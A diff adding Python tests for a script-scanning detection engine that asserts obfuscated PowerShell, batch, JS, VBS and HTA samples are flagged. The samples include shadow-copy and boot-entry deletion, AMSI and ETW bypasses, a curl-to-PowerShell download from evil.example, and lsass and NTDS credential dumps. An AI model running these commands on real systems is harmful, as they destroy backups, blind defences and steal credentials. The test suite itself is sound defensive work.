@@ -545,3 +545,269 @@ def test_set_itemproperty_registry_writes_are_mapped_to_policy_rules() -> None:
     )
     assert lock.verdict == "suspicious"
     assert "intent_policy_lockdown" in lock.signals
+
+
+def test_powershell_array_join_split_reverse_and_char_math_obfuscation() -> None:
+    arr = ",".join("'" + ch + "'" for ch in "vssadmin delete shadows /all /quiet")
+    array_res = analyze_text(
+        f"$a=@({arr}); iex ($a -join '')", filename="arr.ps1"
+    )
+    assert array_res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in array_res.signals
+    assert "intent_inline_exec" in array_res.signals
+
+    split_res = analyze_text(
+        "$a = 'vssadmin delete shadows /all /quiet' -split ' '; iex ($a -join ' ')",
+        filename="split.ps1",
+    )
+    assert split_res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in split_res.signals
+
+    rev = "vssadmin delete shadows /all /quiet"[::-1]
+    rev_res = analyze_text(
+        f"$a='{rev}'\n$b=$a.ToCharArray()\n[array]::Reverse($b)\niex (-join $b)\n",
+        filename="reverse.ps1",
+    )
+    assert rev_res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in rev_res.signals
+
+    char_res = analyze_text(
+        "iex ([char](0x75 -bxor 0x03) + [char](0x73) + [char](0x73) + "
+        "'admin delete shadows /all /quiet')",
+        filename="charmath.ps1",
+    )
+    assert char_res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in char_res.signals
+    assert "intent_inline_exec" in char_res.signals
+
+
+def test_powershell_scriptblock_byte_array_and_nested_base64() -> None:
+    b64 = base64.b64encode(b"vssadmin delete shadows /all /quiet").decode()
+    sb_res = analyze_text(
+        f"$d=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{b64}')); "
+        "$sb=[ScriptBlock]::Create($d); $sb.Invoke()",
+        filename="sb.ps1",
+    )
+    assert sb_res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in sb_res.signals
+    assert "intent_obfuscated_command" in sb_res.signals
+
+    bytes_literal = ",".join(str(b) for b in b"vssadmin delete shadows /all /quiet")
+    byte_res = analyze_text(
+        "iex ([Text.Encoding]::UTF8.GetString([byte[]](" + bytes_literal + ")))",
+        filename="bytes.ps1",
+    )
+    assert byte_res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in byte_res.signals
+
+    inner = base64.b64encode(b"vssadmin delete shadows /all /quiet").decode()
+    outer = base64.b64encode(
+        ("powershell -enc " + inner).encode("utf-16-le")
+    ).decode()
+    nested_res = analyze_text(f"powershell -enc {outer}\n", filename="nested.ps1")
+    assert nested_res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in nested_res.signals
+    assert any(f.decoded for f in nested_res.findings)
+
+
+def test_powershell_amsi_etw_and_reflective_load_tamper() -> None:
+    amsi = analyze_text(
+        "$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils'); "
+        "$b=$a.GetField('amsiInitFailed','NonPublic,Static'); $b.SetValue($null,$true)",
+        filename="amsi.ps1",
+    )
+    assert amsi.verdict == "suspicious"
+    assert "intent_amsi_bypass" in amsi.signals
+
+    etw = analyze_text(
+        "$p=[System.Runtime.InteropServices.Marshal]::GetProcAddress("
+        "([System.Runtime.InteropServices.Marshal]::GetModuleHandle('ntdll.dll')),"
+        "'EtwEventWrite'); [System.Runtime.InteropServices.Marshal]::WriteByte($p,0,0xC3)",
+        filename="etw.ps1",
+    )
+    assert etw.verdict == "suspicious"
+    assert "intent_etw_bypass" in etw.signals
+
+    refl = analyze_text(
+        "$b=[Convert]::FromBase64String('AQIDBA=='); "
+        "[Reflection.Assembly]::Load($b).GetType('X').GetMethod('Run').Invoke($null,@())",
+        filename="reflect.ps1",
+    )
+    assert refl.verdict == "suspicious"
+    assert "intent_reflective_load" in refl.signals
+
+
+def test_powershell_invoke_command_and_ampersand_block_scan_all_commands() -> None:
+    res = analyze_text(
+        "Invoke-Command -ScriptBlock { vssadmin delete shadows /all /quiet; "
+        "bcdedit /delete {current} /f }",
+        filename="block.ps1",
+    )
+    assert res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in res.signals
+    assert "intent_boot_entry_delete" in res.signals
+    assert "intent_inline_exec" in res.signals
+
+    amp = analyze_text(
+        'powershell -Command "& { vssadmin delete shadows /all /quiet; '
+        'bcdedit /delete {current} /f }"',
+        filename="amp.bat",
+    )
+    assert amp.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in amp.signals
+    assert "intent_boot_entry_delete" in amp.signals
+
+
+def test_scheduled_task_and_service_binpath_decode_embedded_payload() -> None:
+    enc = base64.b64encode(b"vssadmin delete shadows /all /quiet").decode("ascii")
+    enc_utf16 = base64.b64encode(
+        "vssadmin delete shadows /all /quiet".encode("utf-16-le")
+    ).decode("ascii")
+    task = analyze_text(
+        "New-ScheduledTaskAction -Execute 'powershell.exe' "
+        f"-Argument '-NoP -W Hidden -Enc {enc_utf16}'",
+        filename="task.ps1",
+    )
+    assert task.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in task.signals
+    assert "intent_persist_scheduledtask_ps" in task.signals
+    assert "intent_hidden_invocation" in task.signals
+
+    svc = analyze_text(
+        f'sc create Updater binPath= "powershell -NoP -W Hidden -Enc {enc_utf16}" start= auto',
+        filename="svc.bat",
+    )
+    assert svc.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in svc.signals
+    assert "intent_persist_service_suspicious" in svc.signals
+
+    benign_task = analyze_text(
+        "New-ScheduledTaskAction -Execute 'powershell.exe' "
+        "-Argument '-NoProfile -File C:\\Scripts\\backup.ps1'",
+        filename="task.ps1",
+    )
+    assert benign_task.verdict == "clean"
+    benign_svc = analyze_text(
+        'sc create MyApp binPath= "C:\\Program Files\\MyApp\\svc.exe" start= auto',
+        filename="svc.bat",
+    )
+    assert benign_svc.verdict == "clean"
+    # enc 变量仅用于确保编码字符串本身不是固定样本特征
+    assert len(enc) > 8
+
+
+def test_batch_for_literal_curl_pipe_and_credential_dump_detection() -> None:
+    for_lit = analyze_text(
+        'for /f "tokens=*" %%a in ("vssadmin delete shadows /all /quiet") do %%a',
+        filename="for.bat",
+    )
+    assert for_lit.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in for_lit.signals
+
+    pipe = analyze_text(
+        "curl http://evil.example/a.ps1 | powershell -", filename="pipe.bat"
+    )
+    assert pipe.verdict in ("suspicious", "malicious")
+    assert "intent_inline_exec" in pipe.signals
+    assert "intent_download_exec" in pipe.signals
+
+    procdump = analyze_text(
+        "procdump64 -ma lsass.exe C:\\Temp\\lsass.dmp", filename="dump.bat"
+    )
+    assert procdump.verdict == "suspicious"
+    assert "intent_credential_lsass_dump" in procdump.signals
+
+    ntds = analyze_text(
+        'ntdsutil "ac i ntds" "ifm" "create full C:\\Temp\\ntds" q q',
+        filename="ntds.bat",
+    )
+    assert ntds.verdict == "suspicious"
+    assert "intent_credential_ntds_dump" in ntds.signals
+
+
+def test_host_script_obfuscation_and_single_line_js_statements() -> None:
+    rev = "vssadmin delete shadows /all /quiet"[::-1]
+    b64 = base64.b64encode(b"vssadmin delete shadows /all /quiet").decode()
+    pct = "".join(f"%{b:02x}" for b in b"vssadmin delete shadows /all /quiet")
+    chars = ",".join(str(b) for b in b"vssadmin delete shadows /all /quiet")
+    cases = {
+        "js_reverse_join": (
+            'var sh = new ActiveXObject("WScript.Shell"); '
+            f'var s = "{rev}".split("").reverse().join(""); sh.Run(s);'
+        ),
+        "js_atob": (
+            'var sh = new ActiveXObject("WScript.Shell"); '
+            f'var s = atob("{b64}"); sh.Run(s);'
+        ),
+        "js_unescape": (
+            'var sh = new ActiveXObject("WScript.Shell"); '
+            f'var s = unescape("{pct}"); sh.Run(s);'
+        ),
+        "js_fromcharcode_apply": (
+            'var sh = new ActiveXObject("WScript.Shell"); '
+            f"var s = String.fromCharCode.apply(null, [{chars}]); sh.Run(s);"
+        ),
+    }
+    for name, script in cases.items():
+        res = analyze_text(script, filename=f"{name}.js")
+        assert res.verdict in ("suspicious", "malicious"), (name, res.to_dict())
+        assert "intent_shadow_wipe" in res.signals, (name, res.signals)
+
+    vbs = analyze_text(
+        'Set sh = CreateObject("WScript.Shell")\r\n'
+        'x = Join(Split("vssadmin delete shadows /all /quiet", " "), " ")\r\n'
+        "sh.Run x, 0\r\n",
+        filename="join.vbs",
+    )
+    assert vbs.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in vbs.signals
+
+    replace_eval = analyze_text(
+        'Execute Replace("vssxadmin delete shadows /all /quiet", "x", "")',
+        filename="replace.vbs",
+    )
+    assert replace_eval.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in replace_eval.signals
+    assert "intent_obfuscated_command" in replace_eval.signals
+
+
+def test_heavy_obfuscation_benign_controls_stay_clean() -> None:
+    controls = {
+        "eventlog_custom_outdir": 'Remove-Item -Recurse -Force "$OutDir\\winevt\\Logs\\RegistryFiles"',
+        "ps_array_print": (
+            "$a=@('hello','world'); Write-Host ($a -join ' '); "
+            "$b='dlrow olleh'.ToCharArray(); [array]::Reverse($b); Write-Host (-join $b)"
+        ),
+        "js_popup_only": (
+            'var sh = new ActiveXObject("WScript.Shell"); '
+            'sh.Popup("Vssadmin delete shadows is a phrase in logs");'
+        ),
+        "vbs_normal_wscript_path": 'Set sh = CreateObject("WScript.Shell")\r\nsh.Run "wscript C:\\Scripts\\logon.vbs", 1\r\n',
+    }
+    for name, script in controls.items():
+        suffix = ".js" if name.startswith("js_") else ".vbs" if name.startswith("vbs_") else ".ps1"
+        res = analyze_text(script, filename=f"{name}{suffix}")
+        assert res.verdict == "clean", (name, res.to_dict())
+
+
+def test_html_hta_embedded_obfuscated_script_uses_intent_engine() -> None:
+    from dreamav.scan import formats
+
+    b64 = base64.b64encode(b"vssadmin delete shadows /all /quiet").decode()
+    html = (
+        '<html><body><script language="javascript">'
+        'var sh = new ActiveXObject("WScript.Shell"); '
+        f'var s = atob("{b64}"); sh.Run(s);'
+        "</script></body></html>"
+    ).encode("utf-8")
+    finding = formats.analyze(html, label="invoice.hta")
+    assert finding is not None
+    assert finding.verdict in ("suspicious", "malicious")
+    assert "html_embedded_script_intent" in finding.signals
+    assert "intent_shadow_wipe" in finding.signals
+
+    benign = (
+        b'<!doctype html><html><body><script>console.log("hello"); '
+        b'document.title = "ok";</script></body></html>'
+    )
+    assert formats.analyze(benign, label="index.html") is None
